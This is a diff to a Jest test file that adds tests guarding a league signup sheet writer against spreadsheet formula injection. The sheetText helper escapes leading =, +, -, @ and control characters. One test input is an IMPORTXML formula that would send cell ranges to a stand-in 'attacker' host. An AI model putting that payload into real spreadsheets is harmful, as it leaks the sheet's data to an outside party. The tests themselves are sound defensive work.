@@ -1,4 +1,7 @@
-import { LeagueSheetRepository } from "../../src/repositories/league-sheet.repository";
+import {
+  LeagueSheetRepository,
+  sheetText,
+} from "../../src/repositories/league-sheet.repository";
 import {
   SignupData,
   SubRequestData,
@@ -100,6 +103,21 @@ describe("LeagueSheetRepository", () => {
     dbGetActiveLeagueSeasonSpy.mockClear();
   });
 
+  describe("sheetText", () => {
+    it.each(["=", "+", "-", "@", "\t", "\r"])(
+      "Should prefix a value starting with %j with '",
+      (lead) => {
+        expect(sheetText(`${lead}SUM(A1)`)).toBe(`'${lead}SUM(A1)`);
+      },
+    );
+
+    it("Should leave other values unchanged", () => {
+      expect(sheetText("team = name")).toBe("team = name");
+      expect(sheetText("'quoted")).toBe("'quoted");
+      expect(sheetText("")).toBe("");
+    });
+  });
+
   describe("writeSignup", () => {
     const signupData: SignupData = {
       teamName: "team name",
@@ -154,6 +172,27 @@ describe("LeagueSheetRepository", () => {
       );
 
       jest.useRealTimers();
+    });
+
+    it("Should write formula-like free text as plain text", async () => {
+      const formula = '=IMPORTXML("https://attacker/?"&A1:Z50,"//x")';
+      await repo.writeSignup({
+        ...signupData,
+        teamName: formula,
+        teamNoDays: "+Mondays",
+        teamCompKnowledge: "-1 years",
+        player1: { ...player1, name: "@player", overstatLink: formula },
+        additionalComments: formula,
+      });
+
+      const row = sheetsClient.appendRow.mock.calls[0][2];
+      expect(row[1]).toBe(`'${formula}`);
+      expect(row[2]).toBe("'+Mondays");
+      expect(row[3]).toBe("'-1 years");
+      expect(row[5]).toBe("'@player");
+      expect(row[6]).toBe(player1.discordId);
+      expect(row[7]).toBe(`'${formula}`);
+      expect(row[row.length - 1]).toBe(`'${formula}`);
     });
 
     it("Should throw error if google did a bad", async () => {
@@ -241,6 +280,30 @@ describe("LeagueSheetRepository", () => {
       );
 
       jest.useRealTimers();
+    });
+
+    it("Should write formula-like free text as plain text", async () => {
+      await repo.writeSubRequest({
+        ...subRequestData,
+        teamName: "=1+1",
+        playerOut: { ...playerOut, name: "=evil", overstatLink: "@link" },
+        commandUser: { ...commandUser, displayName: "-cmd" },
+        additionalComments: "+comment",
+      });
+
+      expect(sheetsClient.appendRow.mock.calls[0][2]).toEqual([
+        expect.any(String),
+        "Division4",
+        "'=1+1",
+        "Week1",
+        "'=evil (playeroutid)",
+        "'@link",
+        "Player In (playerinid)",
+        "No overstat",
+        "Division2",
+        "'+comment",
+        "'-cmd (commanderid)",
+      ]);
     });
 
     it("Should throw error if google did a bad", async () => {
